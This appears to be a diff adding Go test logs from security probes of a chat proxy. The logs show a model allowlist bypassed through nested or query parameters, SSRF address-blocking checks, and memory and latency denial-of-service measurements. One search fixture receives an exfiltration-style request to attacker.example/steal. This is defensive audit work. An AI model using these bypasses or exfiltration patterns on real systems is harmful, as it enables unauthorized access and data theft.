@@ -1,0 +1,51 @@
+    zz_probe_test.go:59: requestModel(nested session.model) = "gpt-x" ok=true
+    zz_probe_test.go:63: CONTROL POST top-level model=secret-z -> 403 {"error":"model not allowed"}
+    zz_probe_test.go:68: LEAD1 POST /v1/realtime/client_secrets nested model=secret-z -> 200 {"proxied":true}
+    zz_probe_test.go:72: LEAD2 GET /v1/realtime?model=secret-z -> 200 {"proxied":true}
+    zz_probe_test.go:84: LEAD2 upgrade status line: "HTTP/1.1 101 Switching Protocols" ; payload after 101: "Connection: Upgrade\r\nContent-Security-Policy: default-src 'self'; img-src 'self' data:; style-src 'self' 'unsafe-inline'; frame-ancestors 'none'; base-uri 'none'; form-action 'self'\r\nReferrer-Policy: no-referrer\r\nUpgrade: websocket\r\nX-Content-Type-Options: nosniff\r\nX-Frame-Options: DENY\r\n\r\nHELLO-FROM-UPSTREAM"
+    zz_probe_test.go:87: UPSTREAM SAW POST /v1/realtime/client_secrets auth="Bearer server-key" upgrade="" body="{\"model\":\"gpt-x\",\"session\":{\"type\":\"realtime\",\"model\":\"secret-z\"}}"
+    zz_probe_test.go:87: UPSTREAM SAW GET /v1/realtime?model=secret-z auth="Bearer server-key" upgrade="" body=""
+    zz_probe_test.go:87: UPSTREAM SAW GET /v1/responses auth="Bearer server-key" upgrade="websocket" body=""
+--- PASS: TestProbeLead1And2 (0.00s)
+PASS
+ok  	cliproxy-chat/internal/server	0.959s
+    zz_probe_test.go:20: LEAD8 http://localhost/                  -> Get "http://localhost/": dial tcp [::1]:80: blocked address
+    zz_probe_test.go:20: LEAD8 http://127.0.0.1/                  -> Get "http://127.0.0.1/": dial tcp 127.0.0.1:80: blocked address
+    zz_probe_test.go:20: LEAD8 http://localhost.localdomain/      -> Get "http://localhost.localdomain/": dial tcp: lookup localhost.localdomain: no such host
+    zz_probe_test.go:20: LEAD8 http://no-such-host-zz.invalid/    -> Get "http://no-such-host-zz.invalid/": dial tcp: lookup no-such-host-zz.invalid: no such host
+    zz_probe_test.go:24: LEAD8 nip.invalid -> Get "http://127.0.0.1.nip.invalid/": dial tcp: lookup 127.0.0.1.nip.invalid: no such host
+--- PASS: TestProbeLead8 (0.00s)
+    zz_probe_test.go:45: LEAD3 err=<nil> ; fixture received host+uri len=1525 prefix="attacker.example/steal?d=SSSSS"
+--- PASS: TestProbeLead3 (0.00s)
+PASS
+ok  	cliproxy-chat/internal/search	1.746s
+2026/12/05 22:21:12 agent: claude_native failed (upstream error 400: {"error":"bad request"}); cooling off 10m0s
+    zz_probe_test.go:32: LEAD9 user A bad request: err=<nil> native calls=1 cooloffUntil=+10m0s
+    zz_probe_test.go:34: LEAD9 user B normal: err=<nil> native calls=1 (still 1 => skipped) chat/completions calls=2
+--- PASS: TestProbeLead9 (0.00s)
+PASS
+ok  	cliproxy-chat/internal/agent	1.221s
+    zz_probe2_test.go:51: LEAD4 stored=128MB parallel=1 peak HeapInuse=697MB
+    zz_probe2_test.go:51: LEAD4 stored=128MB parallel=4 peak HeapInuse=1517MB
+--- PASS: TestProbeLead4Parallel (1.19s)
+    zz_probe2_test.go:95: LEAD5 attacker goroutines=1 (64MB stored): victim ByID mean=45.635562ms worst=49.288667ms n=66
+    zz_probe2_test.go:95: LEAD5 attacker goroutines=8 (64MB stored): victim ByID mean=48.760143ms worst=367.656125ms n=69
+    zz_probe2_test.go:95: LEAD5 attacker goroutines=32 (64MB stored): victim ByID mean=55.092385ms worst=326.787875ms n=57
+--- PASS: TestProbeLead5Scale (10.90s)
+    zz_probe_test.go:40: stored=8MB tiny PutChat took 5.885708ms err=<nil>
+    zz_probe_test.go:40: stored=32MB tiny PutChat took 22.932625ms err=<nil>
+    zz_probe_test.go:40: stored=64MB tiny PutChat took 45.935791ms err=<nil>
+    zz_probe_test.go:81: LEAD5 user B ByID: baseline=16.21µs ; under 8 tiny-PUT goroutines (A holds 64MB): mean=36.36982ms worst=185.570667ms over 85 calls
+--- PASS: TestProbeLead5 (3.75s)
+    zz_probe_test.go:105: LEAD4 stored 128MB; one ChatsSince returned 8 items, 128MB payload; TotalAlloc delta=256MB (before JSON encode)
+--- PASS: TestProbeLead4 (0.72s)
+    zz_probe_test.go:129: LEAD6 rows=1000: ByID(attacker)=199.354µs ByID(other user, no rows)=13.941µs
+    zz_probe_test.go:129: LEAD6 rows=10000: ByID(attacker)=1.778541ms ByID(other user, no rows)=14.9µs
+    zz_probe_test.go:129: LEAD6 rows=100000: ByID(attacker)=18.105066ms ByID(other user, no rows)=15.091µs
+--- PASS: TestProbeLead6 (0.51s)
+    zz_probe_test.go:142: LEAD7 model len=1024 stored len=1024 db+wal growth=8240 bytes
+    zz_probe_test.go:142: LEAD7 model len=1048576 stored len=1048576 db+wal growth=1067080 bytes
+    zz_probe_test.go:142: LEAD7 model len=8388608 stored len=8388608 db+wal growth=17940600 bytes
+--- PASS: TestProbeLead7 (0.04s)
+PASS
+ok  	cliproxy-chat/internal/users	18.600s
